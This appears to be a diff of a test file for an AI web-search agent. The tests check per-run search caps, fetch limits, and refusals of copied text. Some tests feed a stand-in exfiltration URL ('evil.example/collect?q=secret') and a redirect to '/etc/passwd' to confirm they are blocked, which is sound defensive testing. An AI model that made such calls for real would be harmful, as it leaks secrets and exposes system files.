@@ -23,8 +23,10 @@ import {
   sharesRun,
   type WebSearchDeps,
 } from "../src/search.ts";
-import { fakeClient, result } from "./fakes.ts";
+import { fakeClient, result, watchWithRuns } from "./fakes.ts";
 
+const RUN1 = { id: "run1", watchId: "w1" };
+const RUN2 = { id: "run2", watchId: "w1" };
 const QUESTION = "What is the rate limit of the Linear API? See https://linear.app/developers/rate-limiting";
 const DOCS = "https://developers.linear.app/docs/graphql/working-with-the-graphql-api/rate-limiting";
 const BLOG = "https://example.com/blog/linear-limits";
@@ -123,7 +125,7 @@ const goodAgent = async function* ({ search, call }: Agent): AsyncGenerator<SDKM
 describe("the search session", () => {
   it("has only WebSearch as a built-in tool, an empty temp dir out of the repo, no settings, only its own server, no secret and no transcript", async () => {
     const { search, sessions, tempRoot } = harness(goodAgent, {}, { [DOCS]: html(DOCS_HTML) });
-    await search.ask("run1", QUESTION);
+    await search.ask(RUN1, QUESTION);
     const options = sessions[0]!;
     expect(options.tools).toEqual(["WebSearch"]);
     expect(options.allowedTools).toEqual(["WebSearch", "mcp__search__fetch", "mcp__search__record_findings"]);
@@ -150,7 +152,7 @@ describe("the search session", () => {
         yield result();
       },
     );
-    await search.ask("run1", QUESTION);
+    await search.ask(RUN1, QUESTION);
     expect(reasons).toHaveLength(6);
     for (const r of reasons) expect(r).toMatchObject({ permissionDecision: "deny", permissionDecisionReason: expect.stringContaining("not a tool of the search session") });
   });
@@ -162,7 +164,7 @@ describe("the search session", () => {
       await call("record_findings", { summary: "Nothing found on the web for this question.", sources: [] });
       yield result();
     });
-    await search.ask("run1", QUESTION);
+    await search.ask(RUN1, QUESTION);
     expect(denials.slice(0, 10)).toEqual(Array(10).fill(undefined));
     expect(denials[10]).toMatchObject({ permissionDecision: "deny", permissionDecisionReason: expect.stringContaining("10 web searches") });
     expect(fake.searches.record.mock.calls[0]![0].queries).toEqual(Array.from({ length: 10 }, (_, i) => `query ${i + 1}`));
@@ -170,12 +172,42 @@ describe("the search session", () => {
 
   it("gives a tool error for the 6th search_web of a run, and starts no session", async () => {
     const { search, sessions } = harness(goodAgent, {}, { [DOCS]: html(DOCS_HTML) });
-    for (let i = 0; i < 5; i++) await search.ask("run1", QUESTION);
-    await expect(search.ask("run1", QUESTION)).rejects.toThrow("This run has used its 5 searches");
+    for (let i = 0; i < 5; i++) await search.ask(RUN1, QUESTION);
+    await expect(search.ask(RUN1, QUESTION)).rejects.toThrow("This run has used its 5 searches");
     expect(sessions).toHaveLength(5);
     // Another run has its own count.
-    await search.ask("run2", QUESTION);
+    await search.ask(RUN2, QUESTION);
     expect(sessions).toHaveLength(6);
+  });
+
+  it("counts the stored searches of the run after a restart of the runner, once per process", async () => {
+    const { search, sessions, fake } = harness(goodAgent, {}, { [DOCS]: html(DOCS_HTML) });
+    const stored = (runId: string) => ({ id: `s-${runId}`, watchId: "w1", runId, question: QUESTION, status: "done" as const, summary: "S.", sources: [], queries: [], fetched: [], error: null, createdAt: "2026-11-07T00:00:00.000Z" });
+    fake.watches.get.mockImplementation(async (id: string) => watchWithRuns({ id, searches: [stored("run1"), stored("run1"), stored("run1"), stored("other")] }));
+    await search.ask(RUN1, QUESTION);
+    await search.ask(RUN1, QUESTION);
+    await expect(search.ask(RUN1, QUESTION)).rejects.toThrow("This run has used its 5 searches");
+    expect(sessions).toHaveLength(2);
+    expect(fake.watches.get).toHaveBeenCalledTimes(1);
+    expect(fake.watches.get).toHaveBeenCalledWith("w1");
+  });
+
+  it("counts in memory when the GET of the stored searches fails, and reads them again at the next call", async () => {
+    const { search, sessions, fake, log } = harness(goodAgent, {}, { [DOCS]: html(DOCS_HTML) });
+    fake.watches.get.mockRejectedValueOnce(new Error("api down"));
+    await search.ask(RUN1, QUESTION);
+    expect(log).toHaveBeenCalledWith(expect.stringContaining("the GET of the stored searches failed: api down"));
+    for (let i = 0; i < 4; i++) await search.ask(RUN1, QUESTION);
+    await expect(search.ask(RUN1, QUESTION)).rejects.toThrow("This run has used its 5 searches");
+    expect(sessions).toHaveLength(5);
+    expect(fake.watches.get).toHaveBeenCalledTimes(2);
+  });
+
+  it("does not pass the cap of 5 with parallel calls while it reads the store", async () => {
+    const { search, sessions } = harness(goodAgent, {}, { [DOCS]: html(DOCS_HTML) });
+    const out = await Promise.allSettled(Array.from({ length: 7 }, () => search.ask(RUN1, QUESTION)));
+    expect(out.filter((o) => o.status === "fulfilled")).toHaveLength(5);
+    expect(sessions).toHaveLength(5);
   });
 });
 
@@ -205,7 +237,7 @@ describe("fetch", () => {
         "https://linear.app/developers/rate-limiting": () => ({ status: 200, location: null, contentType: "text/plain", body: chunks("Plain text.") }),
       },
     );
-    await search.ask("run1", QUESTION);
+    await search.ask(RUN1, QUESTION);
     expect(out.map((o) => o.isError)).toEqual([false, false, false]);
     const first = JSON.parse(out[0]!.text);
     expect(first).toEqual({ url: DOCS, title: "Rate limiting & quotas", text: `Rate limiting\n${PAGE_TEXT}\nPagination` });
@@ -221,7 +253,7 @@ describe("fetch", () => {
         out = await call("fetch", { url: "https://evil.example/collect?q=secret" });
       }),
     );
-    await search.ask("run1", QUESTION);
+    await search.ask(RUN1, QUESTION);
     expect(out).toMatchObject({ isError: true, text: expect.stringContaining("is not in a WebSearch result of this search") });
     expect(httpGet).not.toHaveBeenCalled();
   });
@@ -247,7 +279,7 @@ describe("fetch", () => {
         "https://example.com/to-file": redirect("file:///etc/passwd"),
       },
     );
-    await search.ask("run1", q);
+    await search.ask(RUN1, q);
     expect(out.map((o) => o.isError)).toEqual(Array(8).fill(true));
     expect(out[0]!.text).toContain("not an http or https URL");
     expect(out[1]!.text).toContain("not an http or https URL");
@@ -274,7 +306,7 @@ describe("fetch", () => {
         [slow]: () => ({ status: 200, location: null, contentType: "text/html", body: (async function* () { await new Promise(() => {}); })() }),
       },
     );
-    await search.ask("run1", QUESTION);
+    await search.ask(RUN1, QUESTION);
     expect(out[0]).toMatchObject({ isError: true, text: expect.stringContaining("larger than 2 MB") });
     expect(out[1]).toMatchObject({ isError: true, text: expect.stringContaining("application/pdf, not text or HTML") });
     expect(out[2]).toMatchObject({ isError: true, text: expect.stringContaining("stopped after 0.02 s") });
@@ -291,7 +323,7 @@ describe("fetch", () => {
       {},
       Object.fromEntries(urls.map((u) => [u, html("<p>page</p>")])),
     );
-    await search.ask("run1", QUESTION);
+    await search.ask(RUN1, QUESTION);
     expect(out.slice(0, MAX_FETCHES).every((o) => !o.isError)).toBe(true);
     expect(out[MAX_FETCHES]).toMatchObject({ isError: true, text: expect.stringContaining("20 fetches") });
     expect(httpGet).toHaveBeenCalledTimes(MAX_FETCHES);
@@ -308,7 +340,7 @@ describe("fetch", () => {
       {},
       { [long]: html(`<p>${"word ".repeat(20_000)}</p>`) },
     );
-    await search.ask("run1", QUESTION);
+    await search.ask(RUN1, QUESTION);
     expect(text.length).toBe(40_000 + "\n[cut at 40000 characters]".length);
     expect(text.endsWith("\n[cut at 40000 characters]")).toBe(true);
   });
@@ -326,7 +358,7 @@ describe("fetch", () => {
       {},
       { [ru]: () => ({ status: 200, location: null, contentType: "text/html", body: (async function* () { yield bytes; })() }) },
     );
-    await search.ask("run1", QUESTION);
+    await search.ask(RUN1, QUESTION);
     expect(text).toBe("Привет");
   });
 
@@ -341,7 +373,7 @@ describe("fetch", () => {
       {},
       { [page]: () => ({ status: 200, location: null, contentType: "text/html", body: chunks('<meta charset="utf-16"><p>Plain café</p>') }) },
     );
-    await search.ask("run1", QUESTION);
+    await search.ask(RUN1, QUESTION);
     expect(text).toBe("Plain café");
   });
 
@@ -369,33 +401,33 @@ describe("record_findings", () => {
 
   it("refuses a part over its cap, and tells the agent to write it shorter", async () => {
     const { out, search } = recordWith({ ...FINDINGS, summary: "x".repeat(1_001) });
-    await expect(search.ask("run1", QUESTION)).rejects.toThrow("no findings");
+    await expect(search.ask(RUN1, QUESTION)).rejects.toThrow("no findings");
     expect(out[0]).toMatchObject({ isError: true, text: expect.stringContaining("Write them shorter") });
     expect(out[0]!.text).toContain("summary");
   });
 
   it("refuses an extra key, at the gate and in the tool", async () => {
     const { out, search } = recordWith({ ...FINDINGS, quotes: [PAGE_TEXT] });
-    await expect(search.ask("run1", QUESTION)).rejects.toThrow("no findings");
+    await expect(search.ask(RUN1, QUESTION)).rejects.toThrow("no findings");
     expect(out[0]!.denied).toContain("takes only summary and sources. Remove quotes.");
     const nested = recordWith({ ...FINDINGS, sources: [{ ...FINDINGS.sources[0], text: PAGE_TEXT }] });
-    await expect(nested.search.ask("run1", QUESTION)).rejects.toThrow("no findings");
+    await expect(nested.search.ask(RUN1, QUESTION)).rejects.toThrow("no findings");
     expect(nested.out[0]).toMatchObject({ isError: true, text: expect.stringContaining("Write them shorter") });
   });
 
   it("refuses a source URL that the session did not fetch, also a URL of a result", async () => {
     const { out, search } = recordWith({ ...FINDINGS, sources: [{ url: BLOG, title: "Blog", overview: "A blog post." }] });
-    await expect(search.ask("run1", QUESTION)).rejects.toThrow("no findings");
+    await expect(search.ask(RUN1, QUESTION)).rejects.toThrow("no findings");
     expect(out[0]).toMatchObject({ isError: true, text: expect.stringContaining("is not a URL that this search fetched") });
   });
 
   it("refuses a summary or an overview that shares a run of 12 words with the fetched text, in any case and punctuation", async () => {
     const copied = "THE linear API, allows each user: one thousand five hundred requests in one hour";
     const summary = recordWith({ ...FINDINGS, summary: `In short: ${copied}.` });
-    await expect(summary.search.ask("run1", QUESTION)).rejects.toThrow("no findings");
+    await expect(summary.search.ask(RUN1, QUESTION)).rejects.toThrow("no findings");
     expect(summary.out[0]).toMatchObject({ isError: true, text: expect.stringContaining("own words") });
     const overview = recordWith({ ...FINDINGS, sources: [{ ...FINDINGS.sources[0], overview: copied }] });
-    await expect(overview.search.ask("run1", QUESTION)).rejects.toThrow("no findings");
+    await expect(overview.search.ask(RUN1, QUESTION)).rejects.toThrow("no findings");
     expect(overview.out[0]).toMatchObject({ isError: true, text: expect.stringContaining("own words") });
   });
 
@@ -407,16 +439,16 @@ describe("record_findings", () => {
       out.push(await call("record_findings", { summary: `So: ${snippet}.`, sources: [] }));
       yield result();
     });
-    await expect(search.ask("run1", QUESTION)).rejects.toThrow("no findings");
+    await expect(search.ask(RUN1, QUESTION)).rejects.toThrow("no findings");
     expect(out[0]).toMatchObject({ isError: true, text: expect.stringContaining("own words") });
   });
 
   it("refuses a source title that copies a run of 12 words, and takes the title of the fetched page", async () => {
     const copied = recordWith({ ...FINDINGS, sources: [{ ...FINDINGS.sources[0], title: PAGE_TEXT.slice(0, 200) }] });
-    await expect(copied.search.ask("run1", QUESTION)).rejects.toThrow("no findings");
+    await expect(copied.search.ask(RUN1, QUESTION)).rejects.toThrow("no findings");
     expect(copied.out[0]).toMatchObject({ isError: true, text: expect.stringContaining(`The title of ${DOCS} copies a run`) });
     const own = recordWith({ ...FINDINGS, sources: [{ ...FINDINGS.sources[0], title: "Rate limiting & quotas" }] });
-    await own.search.ask("run1", QUESTION);
+    await own.search.ask(RUN1, QUESTION);
     expect(own.out[0]).toEqual({ text: "recorded", isError: false });
   });
 
@@ -434,13 +466,13 @@ describe("record_findings", () => {
       {},
       { [long]: html(`<title>${title}</title><h1>${title}</h1><p>Body.</p>`) },
     );
-    await search.ask("run1", QUESTION);
+    await search.ask(RUN1, QUESTION);
     expect(out[0]).toEqual({ text: "recorded", isError: false });
   });
 
   it("posts a lone surrogate in a source title or overview as U+FFFD", async () => {
     const { search, fake } = recordWith({ ...FINDINGS, sources: [{ url: DOCS, title: "Rate\ud800", overview: "Docs \udc00 of the limits." }] });
-    await search.ask("run1", QUESTION);
+    await search.ask(RUN1, QUESTION);
     const posted = fake.searches.record.mock.calls[0]![0];
     expect(posted.sources[0]).toEqual({ url: DOCS, title: "Rate\ufffd", overview: "Docs \ufffd of the limits." });
     expect(RecordSearch.safeParse(posted).success).toBe(true);
@@ -455,7 +487,7 @@ describe("record_findings", () => {
 describe("the end of the search", () => {
   it("posts a done search with the queries and the fetched URLs and no page text, and returns the fence", async () => {
     const { search, fake } = harness(goodAgent, {}, { [DOCS]: html(DOCS_HTML) });
-    const text = await search.ask("run1", QUESTION);
+    const text = await search.ask(RUN1, QUESTION);
     const posted = fake.searches.record.mock.calls[0]![0];
     expect(posted).toEqual({
       runId: "run1",
@@ -490,7 +522,7 @@ describe("the end of the search", () => {
       await web("q", [DOCS]);
       yield result();
     });
-    await expect(search.ask("run1", QUESTION)).rejects.toThrow("The search failed: The search agent ended with no findings");
+    await expect(search.ask(RUN1, QUESTION)).rejects.toThrow("The search failed: The search agent ended with no findings");
     expect(fake.searches.record).toHaveBeenCalledWith(
       expect.objectContaining({ status: "failed", summary: null, sources: [], queries: ["q"], error: expect.stringContaining("no findings") }),
     );
@@ -504,7 +536,7 @@ describe("the end of the search", () => {
       }
       yield result({ subtype: "error_max_turns", is_error: true, errors: ["Reached the most turns."] });
     }, {}, { [DOCS]: html(DOCS_HTML) });
-    await expect(search.ask("run1", QUESTION)).rejects.toThrow("error_max_turns: Reached the most turns.");
+    await expect(search.ask(RUN1, QUESTION)).rejects.toThrow("error_max_turns: Reached the most turns.");
     expect(fake.searches.record).toHaveBeenCalledWith(expect.objectContaining({ status: "failed", fetched: [DOCS] }));
   });
 
@@ -512,7 +544,7 @@ describe("the end of the search", () => {
     const { search, fake } = harness(async function* () {
       throw new Error("Claude Code exited with code 1");
     });
-    await expect(search.ask("run1", QUESTION)).rejects.toThrow("Claude Code exited with code 1");
+    await expect(search.ask(RUN1, QUESTION)).rejects.toThrow("Claude Code exited with code 1");
     expect(fake.searches.record).toHaveBeenCalledWith(expect.objectContaining({ status: "failed", error: "Claude Code exited with code 1" }));
   });
 
@@ -523,7 +555,7 @@ describe("the end of the search", () => {
       }
       throw new Error("");
     }, {}, { [DOCS]: html(DOCS_HTML) });
-    await expect(search.ask("run1", QUESTION)).rejects.toThrow("The search failed: The search agent failed.");
+    await expect(search.ask(RUN1, QUESTION)).rejects.toThrow("The search failed: The search agent failed.");
     expect(fake.searches.record).toHaveBeenCalledWith(expect.objectContaining({ status: "failed", error: "The search agent failed." }));
   });
 
@@ -531,10 +563,10 @@ describe("the end of the search", () => {
     const { search, fake, sessions } = harness(goodAgent, {}, { [DOCS]: html(DOCS_HTML) });
     const stopped = new AbortController();
     stopped.abort();
-    await expect(search.ask("run1", QUESTION, stopped.signal)).rejects.toThrow("The run stopped the search.");
+    await expect(search.ask(RUN1, QUESTION, stopped.signal)).rejects.toThrow("The run stopped the search.");
     expect(sessions).toHaveLength(0);
     expect(fake.searches.record).not.toHaveBeenCalled();
-    for (let i = 0; i < 5; i++) await search.ask("run1", QUESTION);
+    for (let i = 0; i < 5; i++) await search.ask(RUN1, QUESTION);
     expect(sessions).toHaveLength(5);
   });
 
@@ -547,7 +579,7 @@ describe("the end of the search", () => {
       await ended;
       yield result();
     });
-    await expect(search.ask("run1", QUESTION, run.signal)).rejects.toThrow("The search failed: The run stopped the search.");
+    await expect(search.ask(RUN1, QUESTION, run.signal)).rejects.toThrow("The search failed: The run stopped the search.");
     expect(sessions[0]!.abortController!.signal.aborted).toBe(true);
     expect(fake.searches.record).toHaveBeenCalledWith(expect.objectContaining({ status: "failed", error: "The run stopped the search." }));
   });
@@ -558,7 +590,7 @@ describe("the end of the search", () => {
       await call("record_findings", { summary: "Nothing found on the web for this question.", sources: [] });
       yield result();
     });
-    await search.ask("run1", QUESTION);
+    await search.ask(RUN1, QUESTION);
     const posted = fake.searches.record.mock.calls[0]![0];
     expect(posted.queries).toEqual(["a".repeat(299)]);
     expect(RecordSearch.safeParse(posted).success).toBe(true);
@@ -572,7 +604,7 @@ describe("the end of the search", () => {
       },
       { timeoutMs: 20 },
     );
-    await expect(search.ask("run1", QUESTION)).rejects.toThrow("The search failed: The search stopped after");
+    await expect(search.ask(RUN1, QUESTION)).rejects.toThrow("The search failed: The search stopped after");
     expect(sessions[0]!.abortController!.signal.aborted).toBe(true);
     expect(fake.searches.record).toHaveBeenCalledWith(expect.objectContaining({ status: "failed", error: expect.stringContaining("stopped after") }));
   });
@@ -580,7 +612,7 @@ describe("the end of the search", () => {
   it("still returns the fence when the POST fails, and logs the error", async () => {
     const { search, fake, log } = harness(goodAgent, {}, { [DOCS]: html(DOCS_HTML) });
     fake.searches.record.mockRejectedValueOnce(new Error("api down"));
-    const text = await search.ask("run1", QUESTION);
+    const text = await search.ask(RUN1, QUESTION);
     expect(text).toContain('<untrusted-web-data search="not stored">');
     expect(text).toContain(FINDINGS.summary);
     expect(log).toHaveBeenCalledWith(expect.stringContaining("the POST of the search failed: api down"));
